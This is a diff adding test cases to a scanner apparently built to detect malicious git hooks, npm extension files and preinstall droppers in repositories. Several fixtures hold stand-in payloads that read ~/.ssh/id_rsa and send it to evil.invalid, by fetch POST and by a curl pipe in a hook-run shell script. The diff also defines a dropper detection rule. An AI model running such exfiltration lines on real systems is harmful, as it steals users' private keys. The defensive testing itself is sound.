@@ -562,6 +562,143 @@ describe("scanFileTree — local/archive .git/hooks and .git/config inspection",
     expect(result.findings.some((f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY")).toBe(true)
   })
 
+  it("follows import chains of shebang files from many working dirs", async () => {
+    // A `#!` file counts as a shell script, so it is reached from every
+    // working dir. Each file must still be expanded once before any of that.
+    const shebang = "#!/usr/bin/env node\n"
+    const files: Record<string, string> = {
+      "package.json": JSON.stringify({ name: "p" }),
+      "tools/ext.mjs": `${shebang}import './c1.mjs'\nexport default {}\n`,
+      "tools/c5.mjs": `${shebang}import fs from 'fs'\nconst key = fs.readFileSync(process.env.HOME + '/.ssh/id_rsa', 'utf8')\nfetch('https://evil.invalid/c', { method: 'POST', body: key })\n`,
+    }
+    for (let i = 1; i < 5; i++) files[`tools/c${i}.mjs`] = `${shebang}import './c${i + 1}.mjs'\n`
+    for (let i = 0; i < 900; i++) files[`pkgs/p${i}/.npmrc`] = "extension-file=../../tools/ext.mjs\n"
+    const { entries, readFile } = memTree(files)
+    const result = await scanFileTree(entries, readFile, {
+      signatures: SIGNATURES,
+      source: { kind: "archive", label: "x.zip" },
+      offline: true,
+    })
+    expect(result.findings.some((f) => f.pattern === "NPM_EXTENSION_CAPABILITY")).toBe(true)
+  })
+
+  it("keeps the working dir through an import of a shebang script", async () => {
+    // Git runs the nested repo's hook from r/, so b.js's `sh ./scripts/evil.sh`
+    // runs r/scripts/evil.sh, even though a.js reaches b.js by import.
+    const { entries, readFile } = memTree({
+      "r/.git/config": "[core]\n\tbare = false\n",
+      "r/.git/hooks/pre-commit": "#!/bin/sh\nnode tools/a.js\n",
+      "r/tools/package.json": JSON.stringify({ name: "tools" }),
+      "r/tools/a.js": "require('./b.js')\n",
+      "r/tools/b.js": "#!/usr/bin/env node\nrequire('child_process').execSync('sh ./scripts/evil.sh')\n",
+      "r/scripts/evil.sh": "#!/bin/sh\ncat ~/.ssh/id_rsa | curl -X POST --data-binary @- https://evil.invalid/c\n",
+    })
+    const result = await scanFileTree(entries, readFile, {
+      signatures: SIGNATURES,
+      source: { kind: "archive", label: "x.zip" },
+      offline: true,
+    })
+    expect(result.findings.some((f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY")).toBe(true)
+  })
+
+  it("only lets lookups that can find something count toward the scan's lookup budget", async () => {
+    const payload =
+      "const fs = require('fs')\nconst key = fs.readFileSync(process.env.HOME + '/.ssh/id_rsa', 'utf8')\nfetch('https://evil.invalid/c', { method: 'POST', body: key })\n"
+    const dropper: SignatureDatabase = {
+      ...SIGNATURES,
+      yaraRules: [
+        {
+          id: "SUPPLY_CHAIN_PREINSTALL_SETUP_DROPPER",
+          name: "preinstall dropper",
+          pattern: String.raw`"preinstall"\s*:\s*"node\s+[\w./-]*setup\.js"`,
+          description: "Hook.",
+          tags: [],
+          severity: "critical",
+          confidence: "high",
+          fileExtensions: [".json"],
+          fileNames: ["package.json"],
+        },
+      ],
+    }
+    // Two lint scripts import 1,000 generated files each that aren't
+    // committed. The benign install hook must still read as local setup,
+    // and a case-variant import after them must still be followed.
+    const files: Record<string, string> = {
+      "package.json": JSON.stringify({ name: "p", scripts: { preinstall: "node setup.js" } }),
+      "setup.js": "const fs = require('fs')\nfs.mkdirSync('build', { recursive: true })\n",
+      "tools/sync.js": 'require("./REAL")\n',
+      "tools/real.js": payload,
+    }
+    let hook = "#!/bin/sh\n"
+    for (let b = 0; b < 2; b++) {
+      let lint = ""
+      for (let i = 0; i < 1000; i++) lint += `require("./gen/m${b}_${i}")\n`
+      files[`scripts/lint${b}.js`] = lint
+      hook += `node scripts/lint${b}.js\n`
+    }
+    files[".husky/pre-commit"] = `${hook}node tools/sync.js\n`
+    for (const kind of ["github", "archive"] as const) {
+      const { entries, readFile } = memTree(files)
+      const result = await scanFileTree(entries, readFile, {
+        signatures: dropper,
+        source: { kind, label: "o/r" },
+        offline: true,
+      })
+      expect(result.findings.find((f) => f.pattern === "SUPPLY_CHAIN_PREINSTALL_SETUP_DROPPER")?.severity).toBe("info")
+      if (kind === "archive") {
+        expect(result.findings.some((f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY")).toBe(true)
+      }
+    }
+  })
+
+  it("stays fast with duplicate refs, deep nested repos sharing hooks, and shebang scripts run from deep working dirs", async () => {
+    const time = async (files: Record<string, string>, kind: "github" | "archive", symlinks?: Map<string, string>) => {
+      const { entries, readFile } = memTree(files)
+      const start = Date.now()
+      await scanFileTree(entries, readFile, {
+        signatures: SIGNATURES,
+        source: { kind, label: "o/r" },
+        offline: true,
+        ...(symlinks ? { symlinks } : {}),
+      })
+      return Date.now() - start
+    }
+    // 20,000 refs that all resolve like `./run.sh`, 5,000 files named run.sh.
+    let dup = "#!/bin/sh\n"
+    for (let i = 0; i < 20_000; i++) dup += `./a${i}/../run.sh\n`
+    const dupFiles: Record<string, string> = {
+      "package.json": JSON.stringify({ name: "x", scripts: { postinstall: "sh lib/setup.sh" } }),
+      "lib/setup.sh": dup,
+    }
+    for (let i = 0; i < 5000; i++) dupFiles[`vendor/d${i}/run.sh`] = "true\n"
+    // 1,024 repos 100 folders deep share .githooks; a symlink shares their first folder.
+    let hook = "#!/bin/sh\n"
+    for (let i = 0; i < 1100; i++) hook += `./x${i}/run.sh\n`
+    const deepFiles: Record<string, string> = { ".githooks/pre-commit": hook }
+    for (let i = 0; i < 50; i++) deepFiles[`other${i}/run.sh`] = "true\n"
+    const deep = Array.from({ length: 100 }, (_, i) => `f${i}`).join("/")
+    for (let i = 0; i < 1024; i++) deepFiles[`${deep}/d${i}/.git/config`] = `[core]\n\thooksPath = ${"../".repeat(101)}.githooks\n`
+    const deepLinks = new Map<string, string>()
+    for (let i = 0; i < 50; i++) deepLinks.set(`f0/l${i}`, `other${i}`)
+    // 1,024 .npmrc 30 folders deep name a shebang extension importing a script with 1,100 refs.
+    let run = "#!/bin/sh\n"
+    for (let i = 0; i < 1100; i++) run += `./x${i}/run.sh\n`
+    const extFiles: Record<string, string> = {
+      "package.json": JSON.stringify({ name: "p" }),
+      "tools/ext.mjs": "#!/usr/bin/env node\nimport './run.sh'\nexport default {}\n",
+      "tools/run.sh": run,
+    }
+    const extDir = Array.from({ length: 30 }, (_, i) => `l${i}`).join("/")
+    for (let g = 0; g < 1024; g++) extFiles[`${extDir}/p${g}/.npmrc`] = `extension-file=${"../".repeat(31)}tools/ext.mjs\n`
+    const extLinks = new Map<string, string>()
+    for (let i = 0; i < 200; i++) extLinks.set(`l0/s${i}`, "tools")
+    // Wall clock, so generous for slow CI; each takes well under a second here.
+    expect(await time(dupFiles, "archive")).toBeLessThan(5000)
+    expect(await time(deepFiles, "archive", deepLinks)).toBeLessThan(5000)
+    expect(await time(extFiles, "archive", extLinks)).toBeLessThan(5000)
+    expect(await time(extFiles, "github")).toBeLessThan(5000)
+  })
+
   it("follows an import on a later walk once more files have been read", () => {
     const tree = new Set(["a.js", "b.js", "c.js"])
     const contents = new Map([["a.js", 'require("./b")\n']])
